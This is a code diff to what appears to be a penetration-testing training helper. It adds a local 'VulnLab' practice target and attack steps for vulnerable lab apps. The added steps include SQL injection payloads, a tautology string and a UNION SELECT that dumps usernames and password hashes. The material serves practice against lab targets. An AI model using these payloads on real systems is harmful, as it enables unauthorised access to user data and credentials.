@@ -34,6 +34,7 @@ COMMON_PORTS = {
 HTTP_PORTS = {80, 443, 8080, 8081, 8082, 8083, 8084, 8085, 8443, 9200}
 
 APP_SIGS = [
+    ("VulnLab", r"VulnLab|Practice Target"),
     ("DVWA", r"Damn Vulnerable Web App"),
     ("OWASP Juice Shop", r"OWASP Juice Shop|juice-shop"),
     ("bWAPP", r"bWAPP|bee-box"),
@@ -94,6 +95,8 @@ COMMON_SUBS = [
 ]
 
 LAB_TARGETS = [
+    {"name": "VulnLab (runs on Windows)", "port": 5000, "app": "VulnLab",
+     "desc": "Built-in SQLi practice target — run  python labs/vuln_target.py  (no Docker/Kali needed)"},
     {"name": "DVWA", "port": 8081, "app": "DVWA",
      "desc": "Damn Vulnerable Web App — SQLi, XSS, command injection, LFI, brute force"},
     {"name": "OWASP Juice Shop", "port": 8082, "app": "juiceshop",
@@ -172,6 +175,12 @@ SERVICE_STEPS = {
 
 # detected-app steps (usually exploit-phase, often browser-based)
 APP_STEPS = {
+    "VulnLab": [
+        ("exploit", "T1190", "SQL injection (dump all users)", "browser",
+         "Open {url}search?id=1' OR '1'='1   (User ID box)", "Returns EVERY user = SQLi confirmed"),
+        ("exploit", "T1190", "SQL injection (dump password hashes)", "browser",
+         "User ID:  1' UNION SELECT id,user,password,role FROM users-- -", "Username + MD5 password hash for each user"),
+    ],
     "DVWA": [
         ("exploit", "T1190", "SQL injection (DVWA SQLi page)", "browser",
          "DVWA -> SQL Injection -> User ID:  1' OR '1'='1", "Dumps all users = SQLi confirmed"),
